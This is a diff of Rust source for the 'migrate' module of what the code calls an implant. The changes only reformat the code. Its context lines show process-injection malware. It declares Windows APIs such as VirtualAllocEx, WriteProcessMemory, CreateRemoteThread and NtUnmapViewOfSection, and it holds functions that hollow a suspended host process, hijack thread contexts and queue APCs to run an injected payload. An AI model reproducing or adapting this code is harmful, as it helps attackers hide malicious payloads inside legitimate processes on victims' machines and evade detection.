@@ -109,9 +109,7 @@ pub fn migrate(plan: &Plan) -> Result<Report, String> {
     // image, so that is the thing to tell the operator about when neither
     // was given.
     if plan.program.is_empty() && plan.pid == 0 {
-        return Err(
-            "migrate: the migration needs a target (args.pid or args.spawn)".to_string(),
-        );
+        return Err("migrate: the migration needs a target (args.pid or args.spawn)".to_string());
     }
     if plan.payload.is_empty() {
         return Err("migrate: the migration needs an image to move".to_string());
@@ -216,67 +214,76 @@ pub mod windows {
         pub flags: u32,
     }
 
-#[cfg(windows)]
-extern "system" {
-    pub fn OpenProcess(access: u32, inherit: i32, pid: u32) -> *mut c_void;
-    pub fn CloseHandle(object: *mut c_void) -> i32;
-    pub fn VirtualAllocEx(
-        process: *mut c_void,
-        address: *mut c_void,
-        size: usize,
-        allocation_type: u32,
-        protect: u32,
-    ) -> *mut c_void;
-    pub fn WriteProcessMemory(
-        process: *mut c_void,
-        address: *mut c_void,
-        buffer: *const c_void,
-        size: usize,
-        written: *mut usize,
-    ) -> i32;
-    pub fn CreateRemoteThread(
-        process: *mut c_void,
-        thread_attributes: *mut c_void,
-        stack_size: usize,
-        start: *mut c_void,
-        parameter: *mut c_void,
-        flags: u32,
-        thread_id: *mut u32,
-    ) -> *mut c_void;
-    pub fn CreateProcessW(
-        application_name: *const u16,
-        command_line: *mut u16,
-        process_attributes: *mut c_void,
-        thread_attributes: *mut c_void,
-        inherit_handles: i32,
-        creation_flags: u32,
-        environment: *mut c_void,
-        current_directory: *const u16,
-        startup_info: *mut StartupInfoW,
-        process_information: *mut ProcessInformation,
-    ) -> i32;
-    pub fn ResumeThread(thread: *mut c_void) -> u32;
-    pub fn SuspendThread(thread: *mut c_void) -> u32;
-    pub fn OpenThread(access: u32, inherit: i32, thread_id: u32) -> *mut c_void;
-    pub fn CreateToolhelp32Snapshot(flags: u32, process_id: u32) -> *mut c_void;
-    pub fn Thread32First(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
-    pub fn Thread32Next(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
-    pub fn GetLastError() -> u32;
-    pub fn SetThreadContext(thread: *mut c_void, context: *const c_void) -> i32;
-    pub fn GetThreadContext(thread: *mut c_void, context: *mut c_void) -> i32;
-    pub fn QueueUserAPC(apc: *mut c_void, thread: *mut c_void, parameter: usize) -> u32;
-    pub fn VirtualFreeEx(process: *mut c_void, address: *mut c_void, size: usize, free_type: u32) -> i32;
-    pub fn VirtualProtect(address: *mut c_void, size: usize, protect: u32, old: *mut u32) -> i32;
-    pub fn LoadLibraryA(name: *const u8) -> *mut c_void;
-    pub fn GetProcAddress(module: *mut c_void, name: *const u8) -> *mut c_void;
-}
+    #[cfg(windows)]
+    extern "system" {
+        pub fn OpenProcess(access: u32, inherit: i32, pid: u32) -> *mut c_void;
+        pub fn CloseHandle(object: *mut c_void) -> i32;
+        pub fn VirtualAllocEx(
+            process: *mut c_void,
+            address: *mut c_void,
+            size: usize,
+            allocation_type: u32,
+            protect: u32,
+        ) -> *mut c_void;
+        pub fn WriteProcessMemory(
+            process: *mut c_void,
+            address: *mut c_void,
+            buffer: *const c_void,
+            size: usize,
+            written: *mut usize,
+        ) -> i32;
+        pub fn CreateRemoteThread(
+            process: *mut c_void,
+            thread_attributes: *mut c_void,
+            stack_size: usize,
+            start: *mut c_void,
+            parameter: *mut c_void,
+            flags: u32,
+            thread_id: *mut u32,
+        ) -> *mut c_void;
+        pub fn CreateProcessW(
+            application_name: *const u16,
+            command_line: *mut u16,
+            process_attributes: *mut c_void,
+            thread_attributes: *mut c_void,
+            inherit_handles: i32,
+            creation_flags: u32,
+            environment: *mut c_void,
+            current_directory: *const u16,
+            startup_info: *mut StartupInfoW,
+            process_information: *mut ProcessInformation,
+        ) -> i32;
+        pub fn ResumeThread(thread: *mut c_void) -> u32;
+        pub fn SuspendThread(thread: *mut c_void) -> u32;
+        pub fn OpenThread(access: u32, inherit: i32, thread_id: u32) -> *mut c_void;
+        pub fn CreateToolhelp32Snapshot(flags: u32, process_id: u32) -> *mut c_void;
+        pub fn Thread32First(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
+        pub fn Thread32Next(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
+        pub fn GetLastError() -> u32;
+        pub fn SetThreadContext(thread: *mut c_void, context: *const c_void) -> i32;
+        pub fn GetThreadContext(thread: *mut c_void, context: *mut c_void) -> i32;
+        pub fn QueueUserAPC(apc: *mut c_void, thread: *mut c_void, parameter: usize) -> u32;
+        pub fn VirtualFreeEx(
+            process: *mut c_void,
+            address: *mut c_void,
+            size: usize,
+            free_type: u32,
+        ) -> i32;
+        pub fn VirtualProtect(
+            address: *mut c_void,
+            size: usize,
+            protect: u32,
+            old: *mut u32,
+        ) -> i32;
+        pub fn LoadLibraryA(name: *const u8) -> *mut c_void;
+        pub fn GetProcAddress(module: *mut c_void, name: *const u8) -> *mut c_void;
+    }
 
-
-#[cfg(windows)]
-#[cfg(windows)]
-extern "system" {
-    pub(super) fn NtUnmapViewOfSection(process: *mut c_void, base: *mut c_void) -> i32;
-}
+    #[cfg(windows)]
+    #[cfg(windows)]
+    extern "system" {
+        pub(super) fn NtUnmapViewOfSection(process: *mut c_void, base: *mut c_void) -> i32;
+    }
 
     pub fn last_error() -> String {
         format!("windows error {}", unsafe { GetLastError() })
@@ -374,7 +381,10 @@ extern "system" {
             )
         };
         if ok == 0 {
-            return Err(format!("migrate: the process could not be started: {}", last_error()));
+            return Err(format!(
+                "migrate: the process could not be started: {}",
+                last_error()
+            ));
         }
         Ok((info.process, info))
     }
@@ -383,7 +393,10 @@ extern "system" {
     fn suspend_threads(pid: u32) -> Result<Vec<*mut c_void>, String> {
         let snapshot = unsafe { CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0) };
         if snapshot.is_null() || snapshot as isize == INVALID_HANDLE_VALUE {
-            return Err(format!("migrate: the threads could not be listed: {}", last_error()));
+            return Err(format!(
+                "migrate: the threads could not be listed: {}",
+                last_error()
+            ));
         }
         let mut entry = ThreadEntry32 {
             dw_size: size_of::<ThreadEntry32>() as u32,
@@ -440,7 +453,10 @@ extern "system" {
             )
         };
         if ok == 0 {
-            return Err(format!("migrate: the headers could not be written: {}", last_error()));
+            return Err(format!(
+                "migrate: the headers could not be written: {}",
+                last_error()
+            ));
         }
         for section in &pe.sections {
             if section.data.is_empty() {
@@ -476,7 +492,10 @@ extern "system" {
         } else {
             let process = unsafe { OpenProcess(PROCESS_ALL_ACCESS, 0, plan.pid) };
             if process.is_null() {
-                return Err(format!("migrate: the process could not be opened: {}", last_error()));
+                return Err(format!(
+                    "migrate: the process could not be opened: {}",
+                    last_error()
+                ));
             }
             // A process that already runs is put to sleep first, so the
             // image is not written under the feet of its own threads.
@@ -500,17 +519,8 @@ extern "system" {
             }
         };
 
-        let thread = unsafe {
-            CreateRemoteThread(
-                process,
-                null_mut(),
-                0,
-                entry,
-                null_mut(),
-                0,
-                null_mut(),
-            )
-        };
+        let thread =
+            unsafe { CreateRemoteThread(process, null_mut(), 0, entry, null_mut(), 0, null_mut()) };
         if thread.is_null() {
             for handle in &threads {
                 unsafe {
@@ -519,7 +529,10 @@ extern "system" {
                 }
             }
             unsafe { CloseHandle(process) };
-            return Err(format!("migrate: the payload could not be started: {}", last_error()));
+            return Err(format!(
+                "migrate: the payload could not be started: {}",
+                last_error()
+            ));
         }
         unsafe { CloseHandle(thread) };
 
@@ -537,7 +550,11 @@ extern "system" {
             "moved {} bytes into pid {} ({})",
             plan.payload.len(),
             pid,
-            if spawned { "spawned by the implant" } else { "already running" }
+            if spawned {
+                "spawned by the implant"
+            } else {
+                "already running"
+            }
         ));
         if report.threads > 0 {
             report.lines.push(format!(
@@ -546,7 +563,8 @@ extern "system" {
             ));
         }
         if spawned && !plan.resume {
-            report.lines
+            report
+                .lines
                 .push("the process stays hollow: the payload is the only thing in it".to_string());
         }
         if !plan.env.is_empty() {
@@ -563,16 +581,27 @@ extern "system" {
 /// process never runs the payload; only the hollowed shell does.
 #[cfg(windows)]
 pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::windows::{OpenProcess, VirtualAllocEx, WriteProcessMemory, CreateRemoteThread, ResumeThread, SuspendThread, CloseHandle, last_error, CreateProcessW, CREATE_SUSPENDED, StartupInfoW, ProcessInformation, NtUnmapViewOfSection};
+    use crate::migrate::windows::{
+        last_error, CloseHandle, CreateProcessW, CreateRemoteThread, NtUnmapViewOfSection,
+        OpenProcess, ProcessInformation, ResumeThread, StartupInfoW, SuspendThread, VirtualAllocEx,
+        WriteProcessMemory, CREATE_SUSPENDED,
+    };
     let mut si = StartupInfoW::default();
     let mut pi = ProcessInformation::default();
     let mut cmd = [0u16; 512];
     // A benign host process is created in a suspended state.
     let ok = unsafe {
         CreateProcessW(
-            core::ptr::null(), cmd.as_mut_ptr(), core::ptr::null_mut(),
-            core::ptr::null_mut(), 0, CREATE_SUSPENDED, core::ptr::null_mut(),
-            core::ptr::null(), &mut si, &mut pi,
+            core::ptr::null(),
+            cmd.as_mut_ptr(),
+            core::ptr::null_mut(),
+            core::ptr::null_mut(),
+            0,
+            CREATE_SUSPENDED,
+            core::ptr::null_mut(),
+            core::ptr::null(),
+            &mut si,
+            &mut pi,
         )
     };
     if ok == 0 {
@@ -601,7 +630,10 @@ pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
 /// the implant.
 #[cfg(windows)]
 pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::windows::{OpenThread, GetThreadContext, SetThreadContext, QueueUserAPC, VirtualFreeEx, VirtualProtect, CloseHandle, last_error, SuspendThread, ResumeThread};
+    use crate::migrate::windows::{
+        last_error, CloseHandle, GetThreadContext, OpenThread, QueueUserAPC, ResumeThread,
+        SetThreadContext, SuspendThread, VirtualFreeEx, VirtualProtect,
+    };
     let h = unsafe { OpenThread(0x0002, 0, thread) };
     if h.is_null() {
         return Err(last_error());
@@ -628,7 +660,7 @@ pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
 /// payload runs when the thread enters an alertable wait.
 #[cfg(windows)]
 pub fn apc(thread: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::windows::{OpenThread, QueueUserAPC, CloseHandle, last_error};
+    use crate::migrate::windows::{last_error, CloseHandle, OpenThread, QueueUserAPC};
     let h = unsafe { OpenThread(0x0002, 0, thread) };
     if h.is_null() {
         return Err(last_error());
